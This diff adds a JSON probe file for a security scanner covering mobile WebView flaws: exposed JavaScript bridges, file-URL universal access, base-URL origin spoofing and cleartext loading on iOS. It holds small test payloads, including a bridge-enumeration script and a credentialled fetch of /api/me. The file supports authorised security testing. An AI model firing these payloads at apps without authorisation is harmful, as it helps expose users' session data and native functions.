@@ -1,0 +1,80 @@
+{
+  "category": "mobile_webview",
+  "description": "Mobile WebView attack surface (OWASP MASVS v2 / MASTG). Android WebView + iOS WKWebView bugs: JavaScript bridges exposed to loaded content, file:// loaded with setAllowFileAccessFromFileURLs(true), setAllowUniversalAccessFromFileURLs(true) Origin confusion, loadDataWithBaseURL spoofing the page's origin, hostnameVerifier=ALLOW_ALL in HttpsURLConnection, insecure WebResourceRequest URL-handling that lets a deep link smuggle a JS URL. Many bugs surface through HTTP responses the WebView loads, so probes HERE sit beside the standard web-probe surface; the pure static-analysis side belongs in the MASTG static test (mobile-dynamic-agent).",
+  "tags": ["mobile", "android", "ios", "webview", "masvs", "mastg"],
+  "wstg": [],
+  "cwe": ["CWE-749", "CWE-829", "CWE-942", "CWE-1021"],
+  "capec": ["CAPEC-501"],
+  "chains_with": ["xss_dom", "xss_stored", "oauth", "deeplink", "mobile_deeplink"],
+  "prerequisites": ["mobile app bundles a WebView view", "attacker controls at least one loaded URL or deep link"],
+  "contexts": {
+    "javascript_interface_exposed": {
+      "description": "An Android @JavascriptInterface method is callable from any page loaded in the WebView. A loaded page reaches `AndroidBridge.getSecret()` directly. Any content the WebView loads can call any annotated method — remote XSS therefore reaches native code. CVE-2012-6636 for the pre-API-17 getClass() reflection path, plus every modern bridge that forgets to isolate per-origin.",
+      "tech_match": ["android", "webview", "javascriptinterface"],
+      "param_match": [],
+      "probes": [
+        {
+          "payload": "<script>if(typeof AndroidBridge!=='undefined'){document.body.innerText=Object.keys(AndroidBridge).join(',')}</script>",
+          "description": "Enumerate bridge method names from a page the WebView loads.",
+          "matchers": [
+            {"type": "word", "words": ["AndroidBridge", "WebViewBridge", "NativeBridge", "AndroidInterface"], "condition": "or"}
+          ],
+          "severity": "high",
+          "confidence_boost": 60,
+          "variables": {}
+        }
+      ]
+    },
+    "file_url_universal_access": {
+      "description": "setAllowUniversalAccessFromFileURLs(true) lets a file:// page read any origin via XHR. An attacker-controlled HTML in cache or an exported directory steals session cookies by loading the production origin and reading the response.",
+      "tech_match": ["android", "webview", "file://"],
+      "param_match": ["url", "redirect_url", "next", "u"],
+      "probes": [
+        {
+          "payload": "file:///android_asset/exploit.html",
+          "description": "Load a file:// page that then XHRs the authenticated origin.",
+          "matchers": [
+            {"type": "word", "words": ["file:///", "allowFileAccessFromFileURLs", "allowUniversalAccessFromFileURLs"], "condition": "or"}
+          ],
+          "severity": "high",
+          "confidence_boost": 50,
+          "variables": {}
+        }
+      ]
+    },
+    "load_data_base_url_spoof": {
+      "description": "loadDataWithBaseURL(baseUrl, data, mime, enc, historyUrl) renders `data` with the baseUrl's origin. An attacker who controls `data` while the app sets a trusted baseUrl (own domain or https://accounts.google.com) impersonates that origin to any script that reads location.origin / document.domain and to any third-party widget that trusts it.",
+      "tech_match": ["android", "webview"],
+      "param_match": [],
+      "probes": [
+        {
+          "payload": "<script>fetch('/api/me',{credentials:'include'}).then(r=>r.text()).then(t=>document.title=t)</script>",
+          "description": "Confirm the spoofed origin by fetching a credentialled endpoint on it.",
+          "matchers": [
+            {"type": "word", "words": ["loadDataWithBaseURL"], "condition": "or"}
+          ],
+          "severity": "high",
+          "confidence_boost": 55,
+          "variables": {}
+        }
+      ]
+    },
+    "wkwebview_uiwebview_mixed_content": {
+      "description": "iOS WKWebView + NSAllowsArbitraryLoads=YES (ATS disabled) lets a WebView fetch cleartext content inside an otherwise-TLS app — MitM on any Wi-Fi reads auth tokens and session cookies from the WebView. Older UIWebView (deprecated) ignores ATS entirely.",
+      "tech_match": ["ios", "wkwebview", "uiwebview", "ats"],
+      "param_match": [],
+      "probes": [
+        {
+          "payload": "http://example.com/payload.js",
+          "description": "Serve HTTP from a trusted URL the WebView loads; confirm clear-text request.",
+          "matchers": [
+            {"type": "word", "words": ["NSAllowsArbitraryLoads", "NSAllowsArbitraryLoadsInWebContent"], "condition": "or"}
+          ],
+          "severity": "high",
+          "confidence_boost": 45,
+          "variables": {}
+        }
+      ]
+    }
+  }
+}
